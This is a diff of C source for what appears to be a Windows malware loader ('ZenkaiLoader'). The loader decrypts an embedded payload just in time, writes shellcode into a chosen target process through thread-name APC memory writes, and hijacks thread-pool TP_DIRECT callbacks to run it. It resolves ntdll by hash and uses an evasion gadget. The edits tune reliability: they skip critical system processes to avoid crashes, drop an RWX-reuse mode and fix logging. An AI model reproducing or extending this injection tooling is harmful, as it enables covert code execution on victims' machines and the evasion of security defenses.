@@ -601,6 +601,21 @@ static BOOL FindTpInjectTargetProcess(VOID)
         if (dwCurrentPid <= 0x04 || dwCurrentPid == dwCurrentProcessId)
             goto _NEXT_PROCESS;
 
+        // Safety: never target critical system processes. A payload that calls
+        // ExitProcess/ExitThread would kill them and trigger a
+        // CRITICAL_PROCESS_DIED bugcheck (BSOD/reboot).
+        if (_wcsicmp(pwszImageName, L"winlogon.exe") == 0 ||
+            _wcsicmp(pwszImageName, L"csrss.exe")    == 0 ||
+            _wcsicmp(pwszImageName, L"wininit.exe")  == 0 ||
+            _wcsicmp(pwszImageName, L"services.exe") == 0 ||
+            _wcsicmp(pwszImageName, L"lsass.exe")    == 0 ||
+            _wcsicmp(pwszImageName, L"smss.exe")     == 0 ||
+            _wcsicmp(pwszImageName, L"fontdrvhost.exe") == 0)
+        {
+            DBG("[i] Skipping critical process %ws (PID:%lu)", pwszImageName, dwCurrentPid);
+            goto _NEXT_PROCESS;
+        }
+
         // Optional target filter (config.h).
 #if ZENKAI_TARGET_MODE == 1
         if (dwCurrentPid != ZENKAI_TARGET_PID) goto _NEXT_PROCESS;
@@ -1639,12 +1654,11 @@ static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Pa
         goto _END_OF_FUNC;
     }
 
-    DBG("[+] Grandparent: Target Process %ws (PID:%lu, TID:%lu, Kind=%s, Mode=%s)",
+    DBG("[+] Grandparent: Target Process %ws (PID:%lu, TID:%lu, Kind=%s)",
         g_tpInjectTarget.wszProcessName, g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId,
         (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
         (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" :
-                                                               "TP_JOB",
-        g_tpInjectTarget.bReusedRwx ? "REUSED-RWX" : "ALLOCATE");
+                                                               "TP_JOB");
     DBG("[+] Grandparent: TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p",
         g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback);
 
@@ -1661,14 +1675,12 @@ static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Pa
     //   argv[8]  = pTpDirectCallbackVA
     //   argv[9]  = pOriginalCallback   (seed for the restore stub's data slot)
     //   argv[10] = TpObjectFound       (forwarded to Flipper for logging)
-    //   argv[11] = bReusedRwx          (controls Writer alloc path + Flipper protect-flip)
-    //   argv[12] = pReusedRwxBase      (destination when bReusedRwx; 0 otherwise)
     //
     // Writer runs in its own process, so its g_tpInjectTarget is a separate
     // instance. It repopulates it from these argv values on entry.
     //
     swprintf(wszCommandLine, MAX_PATH * 2,
-        L"\"%s\" writer 0x%X 0x%X 0x%p 0x%p 0x%p 0x%p 0x%p 0x%p 0x%X",
+        L"\"%ls\" writer 0x%X 0x%X 0x%p 0x%p 0x%p 0x%p 0x%p 0x%p 0x%X",
         pwszSelfWin32Path,
         g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId,
         g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion,
@@ -1730,12 +1742,11 @@ static int WriterChildMain(IN int argc, IN WCHAR* argv[], IN LPCWSTR pwszSelfNtP
     DBG("[+] Writer: Inherited Target - PID:%lu TID:%lu hProcess=0x%p hThread=0x%p hIoCompletion=0x%p",
         g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId,
         g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion);
-    DBG("[+] Writer: TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p Kind=%s Mode=%s",
+    DBG("[+] Writer: TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p Kind=%s",
         g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback,
         (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
         (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" :
-                                                               "TP_JOB",
-        g_tpInjectTarget.bReusedRwx ? "REUSED-RWX" : "ALLOCATE");
+                                                               "TP_JOB");
 
     // Decrypt the embedded payload just-in-time (wiped after use).
     if (!(pPlaintext = CryptoDecryptPayload(&uPlaintextLen)))
@@ -1757,7 +1768,7 @@ static int WriterChildMain(IN int argc, IN WCHAR* argv[], IN LPCWSTR pwszSelfNtP
     pPlaintext = NULL;
 
     DBG("[+] Writer: Local Wrapped Buffer Composed (%lu stub + %lu payload + %lu Callback-patch = %lu bytes)",
-        (ULONG)sizeof(g_RestoreStubTemplate), (ULONG)sizeof(x64CmdShellcode), (ULONG)sizeof(ULONG_PTR), uWrappedSize);
+        (ULONG)sizeof(g_RestoreStubTemplate), (ULONG)uPlaintextLen, (ULONG)sizeof(ULONG_PTR), uWrappedSize);
     DBG("[+] Writer: Data Slots Seeded - value=0x%p (OriginalCallback), addr=0x%p (&TP_DIRECT.Callback)",
         g_tpInjectTarget.pOriginalCallback, g_tpInjectTarget.pTpDirectCallbackVA);
 
@@ -1769,7 +1780,7 @@ static int WriterChildMain(IN int argc, IN WCHAR* argv[], IN LPCWSTR pwszSelfNtP
     *(ULONG_PTR*)(pWrappedPayload + sizeof(g_RestoreStubTemplate) + uPlaintextLen) = uShellcodeEntry;
 
     DBG("[+] Writer: Shellcode Entry 0x%p Planted At Tail (Offset %lu)",
-        (PVOID)uShellcodeEntry, (ULONG)(sizeof(g_RestoreStubTemplate) + sizeof(x64CmdShellcode)));
+        (PVOID)uShellcodeEntry, (ULONG)(sizeof(g_RestoreStubTemplate) + uPlaintextLen));
 
     if (!WriteMemoryViaThreadNameApc(g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, pAllocatedAddress, pWrappedPayload, uWrappedSize, FALSE))
     {
@@ -1784,12 +1795,11 @@ static int WriterChildMain(IN int argc, IN WCHAR* argv[], IN LPCWSTR pwszSelfNtP
     //   argv[6]     = uWrappedSize
     //   argv[7..8]  = pTpDirectVA, pTpDirectCallbackVA
     //   argv[9]     = MatchedKind
-    //   argv[10]    = bReusedRwx
     //
     // Inherited handles retain HANDLE_FLAG_INHERIT, so they chain down through another
     // PROCESS_CREATE_FLAGS_INHERIT_HANDLES + PS_ATTRIBUTE_HANDLE_LIST without re-duplication.
     //
-    swprintf(wszCommandLine, MAX_PATH * 2, L"\"%s\" flipper 0x%p 0x%p 0x%p 0x%p 0x%X 0x%p 0x%p 0x%X", pwszSelfWin32Path,
+    swprintf(wszCommandLine, MAX_PATH * 2, L"\"%ls\" flipper 0x%p 0x%p 0x%p 0x%p 0x%X 0x%p 0x%p 0x%X", pwszSelfWin32Path,
         g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion,
         pAllocatedAddress, uWrappedSize,
         g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA,
@@ -1840,13 +1850,12 @@ static int FlipperChildMain(IN int argc, IN WCHAR* argv[])
 
     DBG("[+] Flipper: Inherited Handles - hProcess=0x%p hThread=0x%p hIoCompletion=0x%p",
         g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion);
-    DBG("[+] Flipper: Target Layout - pAllocatedAddress=0x%p cbSize=%lu TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p Kind=%s Mode=%s",
+    DBG("[+] Flipper: Target Layout - pAllocatedAddress=0x%p cbSize=%lu TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p Kind=%s",
         pAllocatedAddress, (ULONG)cbSize, g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA,
         (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
         (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" :
         (g_tpInjectTarget.TpObjectFound == TpObjectKindJob)  ? "TP_JOB"  :
-                                                               "<unknown>",
-        g_tpInjectTarget.bReusedRwx ? "REUSED-RWX" : "ALLOCATE");
+                                                               "<unknown>");
 
     if (!HijackTpDirectCallback(pAllocatedAddress, cbSize))
     {
@@ -1871,8 +1880,13 @@ int PipelineEntry(int argc, WCHAR* argv[], LPCWSTR pwszSelfNtPath, LPCWSTR pwszS
     HMODULE     hNtdll      = NULL;
     int         iExitCode   = -1;
 
+    DBG("[+] ZenkaiLoader: pipeline entry (argc=%d)", argc);
+
     if (!(hNtdll = GetModuleHandleH(CRC32B_NTDLLDLL)))
+    {
+        DBG("[!] GetModuleHandleH(ntdll) failed");
         goto _END_OF_FUNC;
+    }
 
     if (!InitializeUnguardGadget(hNtdll, 0))
         goto _END_OF_FUNC;
